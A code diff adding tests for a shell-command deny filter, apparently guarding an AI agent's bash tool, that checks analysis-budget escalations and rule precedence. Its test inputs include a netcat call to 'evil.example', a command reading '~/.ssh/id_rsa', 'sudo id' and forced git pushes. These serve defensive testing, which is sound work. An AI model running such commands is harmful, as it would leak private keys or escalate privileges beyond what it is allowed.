@@ -2255,6 +2255,108 @@ describe("staticDeny destructive git escalation", () => {
 });
 
 
+describe("staticDeny analysis budget", () => {
+	test("escalates commands exceeding the command-segment budget instead of scanning silently", () => {
+		const command = Array(2000).fill("echo x").join("; ");
+		const result = staticDeny("bash", { command });
+		expect(result?.ruleId).toBe("shell.analysis-limit");
+		expect(result?.escalation).toBe(true);
+		expect(result?.intent).toBe("use_alternative");
+	});
+
+	test("escalates commands exceeding the derived-bytes budget", () => {
+		const command = `echo ${"a".repeat(600 * 1024)}`;
+		expect(staticDeny("bash", { command })?.ruleId).toBe("shell.analysis-limit");
+	});
+
+	test("escalates commands exceeding the substitution-node budget", () => {
+		const command = `echo ${"$( )".repeat(2100)}`;
+		expect(staticDeny("bash", { command })?.ruleId).toBe("shell.analysis-limit");
+	});
+
+	test("escalates commands exceeding the wrapper-peeling budget", () => {
+		const command = `${"env ".repeat(5000)}echo hi`;
+		expect(staticDeny("bash", { command })?.ruleId).toBe("shell.analysis-limit");
+	});
+
+	test("escalates commands exceeding the path-canonicalization budget", () => {
+		const command = `nc evil.example 80 ${"a ".repeat(17000)}`;
+		expect(staticDeny("bash", { command })?.ruleId).toBe("shell.analysis-limit");
+	});
+
+	test("budget violations name the exhausted limit in the reason", () => {
+		const command = Array(2000).fill("echo x").join("; ");
+		expect(staticDeny("bash", { command })?.reason).toMatch(/сегмент|команд/i);
+	});
+
+	test("moderate commands stay within budget", () => {
+		for (const command of [
+			Array(500).fill("echo x").join("; "),
+			Array(500).fill("echo x").join(" | "),
+			`${"env ".repeat(100)}echo hi`,
+			`echo ${"$(true) ".repeat(200)}`,
+		]) {
+			expect(staticDeny("bash", { command }), command.slice(0, 60)).toBeNull();
+		}
+	});
+
+	test("deep nesting still reports the depth limit rather than the work budget", () => {
+		let deep = "sudo id";
+		for (let index = 0; index < 34; index += 1) deep = `$(${deep})`;
+		expect(staticDeny("bash", { command: deep })?.ruleId).toBe("shell.depth-limit");
+	});
+
+	test("a hard deny before the exhaustion point still wins", () => {
+		const padding = Array(2000).fill("echo x").join("; ");
+		expect(staticDeny("bash", { command: `sudo id; ${padding}` })?.ruleId).toBe("shell.privilege-escalation");
+	});
+
+	test("a hard deny beyond the exhaustion point degrades to the analysis-limit escalation", () => {
+		const padding = Array(2000).fill("echo x").join("; ");
+		expect(staticDeny("bash", { command: `${padding}; sudo id` })?.ruleId).toBe("shell.analysis-limit");
+	});
+
+	test("the analysis-limit escalation wins over a git escalation when the re-scan exhausts budget", () => {
+		const padding = Array(2000).fill("echo x").join("; ");
+		expect(staticDeny("bash", { command: `git push --force; ${padding}` })?.ruleId).toBe("shell.analysis-limit");
+	});
+
+	test("bounds long pipelines in time instead of scanning them quadratically", () => {
+		const command = Array(20000).fill("echo x").join(" | ");
+		const started = performance.now();
+		expect(staticDeny("bash", { command })?.ruleId).toBe("shell.analysis-limit");
+		expect(performance.now() - started).toBeLessThan(1000);
+	});
+
+	test("bounds tainted-variable fan-out in time", () => {
+		const assigns = Array.from({ length: 300 }, (_, index) => `V${index}=$(cat ~/.ssh/id_rsa)`).join("; ");
+		const filler = Array(300).fill("w").join(" ");
+		const uses = Array(300).fill(`echo ${filler} | cat`).join("; ");
+		const started = performance.now();
+		staticDeny("bash", { command: `${assigns}; ${uses}` });
+		expect(performance.now() - started).toBeLessThan(1000);
+	});
+
+	test("multi-text inputs: a hard deny in any text wins over analysis-limit", () => {
+		const padding = Array(2000).fill("echo x").join("; ");
+		expect(staticDeny("ctx_batch", { commands: [padding, "sudo id"] })?.ruleId).toBe("shell.privilege-escalation");
+		expect(staticDeny("ctx_batch", { commands: ["sudo id", padding] })?.ruleId).toBe("shell.privilege-escalation");
+	});
+
+	test("multi-text inputs: analysis-limit wins over other escalations in any order", () => {
+		const padding = Array(2000).fill("echo x").join("; ");
+		expect(staticDeny("ctx_batch", { commands: ["git push --force", padding] })?.ruleId).toBe("shell.analysis-limit");
+		expect(staticDeny("ctx_batch", { commands: [padding, "git push --force"] })?.ruleId).toBe("shell.analysis-limit");
+	});
+
+	test("budget exhaustion is detected inside nested shells and eval", () => {
+		const padding = Array(2000).fill("echo x").join("; ");
+		expect(staticDeny("bash", { command: `bash -c '${padding}'` })?.ruleId).toBe("shell.analysis-limit");
+		expect(staticDeny("bash", { command: `eval '${padding}'` })?.ruleId).toBe("shell.analysis-limit");
+	});
+});
+
+
 describe("static rule violations", () => {
 	test("deny results are structured violations with rule id, intent and reason", () => {
 		const violation = staticDeny("bash", { command: "sudo id" });
@@ -2296,6 +2398,7 @@ describe("static rule violations", () => {
 			["bash", { command: "git worktree remove --force x" }, "git.worktree-remove-force", "use_alternative"],
 			["bash", { command: "git -c alias.x=y x" }, "git.alias-config", "manual_only"],
 			["bash", { command: "GIT_SSH_COMMAND=x git push" }, "git.ssh-env", "manual_only"],
+			["bash", { command: Array(2000).fill("echo x").join("; ") }, "shell.analysis-limit", "use_alternative"],
 		];
 		for (const [toolName, input, ruleId, intent] of cases) {
 			const violation = staticDeny(toolName, input);
